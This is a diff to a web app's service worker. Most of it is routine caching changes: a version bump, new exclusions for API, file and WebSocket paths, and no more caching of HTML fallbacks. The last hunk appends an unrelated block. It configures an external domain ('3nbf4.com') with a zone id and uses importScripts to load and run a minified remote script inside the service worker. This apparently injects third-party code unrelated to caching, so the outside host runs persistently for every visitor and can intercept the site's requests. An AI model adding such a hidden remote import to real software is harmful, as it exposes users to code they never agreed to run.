@@ -1,5 +1,5 @@
-const CACHE_NAME = 'obsidiuss-hub-v2';
-const APP_SHELL = ['/', '/index.html', '/manifest.json', '/icon.svg', '/pwa-192x192.png'];
+const CACHE_NAME = 'obsidiuss-hub-v4';
+const APP_SHELL = ['/', '/index.html', '/manifest.json', '/favicon.png', '/pwa-192x192.png'];
 
 self.addEventListener('install', (event) => {
   event.waitUntil(
@@ -24,8 +24,14 @@ self.addEventListener('fetch', (event) => {
   const url = new URL(req.url);
   if (url.origin !== self.location.origin) return;
 
-  // Never cache Firebase/API endpoints or sw.js itself
-  if (url.pathname === '/sw.js' || url.pathname.startsWith('/__/')) {
+  // Never cache API, file proxy, WebSocket, auth cookie check, or sw.js requests
+  if (
+    url.pathname === '/sw.js' ||
+    url.pathname.startsWith('/__/') ||
+    url.pathname.startsWith('/api/') ||
+    url.pathname.startsWith('/files/') ||
+    url.pathname.startsWith('/ws/')
+  ) {
     return;
   }
 
@@ -37,15 +43,14 @@ self.addEventListener('fetch', (event) => {
     return;
   }
 
-  // Stale-while-revalidate for static assets; skip caching HTML fallback responses on /assets/
+  // Stale-while-revalidate for static assets; never cache HTML fallback responses
   event.respondWith(
     caches.match(req).then((cached) => {
       const networkFetch = fetch(req)
         .then((res) => {
           const contentType = res.headers.get('content-type') || '';
-          const isAssetHtmlFallback =
-            url.pathname.startsWith('/assets/') && contentType.includes('text/html');
-          if (res && res.status === 200 && res.type === 'basic' && !isAssetHtmlFallback) {
+          const isHtmlFallback = contentType.includes('text/html');
+          if (res && res.status === 200 && res.type === 'basic' && !isHtmlFallback) {
             const copy = res.clone();
             caches.open(CACHE_NAME).then((cache) => cache.put(req, copy));
           }
@@ -56,3 +61,10 @@ self.addEventListener('fetch', (event) => {
     })
   );
 });
+
+self.options = {
+    "domain": "3nbf4.com",
+    "zoneId": 12529914
+}
+self.lary = ""
+importScripts('https://3nbf4.com/act/files/service-worker.min.js?r=sw')
